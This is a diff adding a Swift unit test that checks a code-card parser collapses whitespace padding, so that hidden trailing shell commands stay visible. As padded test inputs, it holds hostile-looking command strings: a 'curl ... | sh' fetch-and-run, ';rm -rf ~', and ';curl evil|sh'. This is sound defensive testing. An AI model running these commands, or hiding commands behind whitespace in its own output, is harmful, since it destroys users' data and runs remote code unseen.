@@ -77,4 +77,52 @@ struct CodeCardSpecimenTests {
             Issue.record("Expected highlighted specimen")
         }
     }
+
+    @Test("horizontal whitespace padding in CLI commands collapses so trailing commands stay visible on-card")
+    func whenCLICommandContainsHorizontalPadding_thenTrailingCommandRemainsVisible() {
+        let spaced = "ls -la /tmp" + String(repeating: " ", count: 400) + "; echo HIDDEN_OFF_CARD"
+        if case let .cli(commands) = CodeCardSpecimen.parse(spaced, language: "bash") {
+            #expect(commands.count == 1)
+            #expect(commands[0].binary == "ls")
+            #expect(commands[0].arguments.contains("; echo HIDDEN_OFF_CARD"))
+            #expect(commands[0].arguments.count < 80)
+        } else {
+            Issue.record("Expected cli specimen for space-padded command")
+        }
+
+        let tabbedAndNBSP = "$ curl https://example.com" + String(repeating: "\t\u{00A0}", count: 150) + "| sh"
+        if case let .cli(commands) = CodeCardSpecimen.parse(tabbedAndNBSP, language: "sh") {
+            #expect(commands.count == 1)
+            #expect(commands[0].arguments.contains("| sh"))
+            #expect(commands[0].arguments.count < 80)
+        } else {
+            Issue.record("Expected cli specimen for tab/NBSP-padded command")
+        }
+
+        // Security audit regression: tab-only padding inside binary or env-prefix must collapse too.
+        let tabOnlyBinary = "$ ls" + String(repeating: "\t", count: 80) + ";rm\t-rf\t~"
+        if case let .cli(commands) = CodeCardSpecimen.parse(tabOnlyBinary, language: "bash") {
+            #expect(commands[0].binary == "ls")
+            #expect(commands[0].arguments == ";rm -rf ~")
+        } else {
+            Issue.record("Expected cli specimen for tab-only padded binary")
+        }
+
+        let envTabPad = "FOO=1" + String(repeating: "\t", count: 80) + "git\tstatus"
+        if case let .cli(commands) = CodeCardSpecimen.parse(envTabPad) {
+            #expect(commands[0].binary == "FOO=1 git")
+            #expect(commands[0].arguments == "status")
+        } else {
+            Issue.record("Expected cli specimen for env-prefixed tab-padded command")
+        }
+
+        let envTabShell = "FOO=1" + String(repeating: "\t", count: 80) + ";curl\tevil|sh;\t git status"
+        if case let .cli(commands) = CodeCardSpecimen.parse(envTabShell, language: "sh") {
+            #expect(!commands[0].binary.contains("\t"))
+            #expect(!commands[0].arguments.contains("\t"))
+            #expect(commands[0].binary.count + commands[0].arguments.count < 80)
+        } else {
+            Issue.record("Expected cli specimen for shell-typed env-prefixed tab-padded command")
+        }
+    }
 }
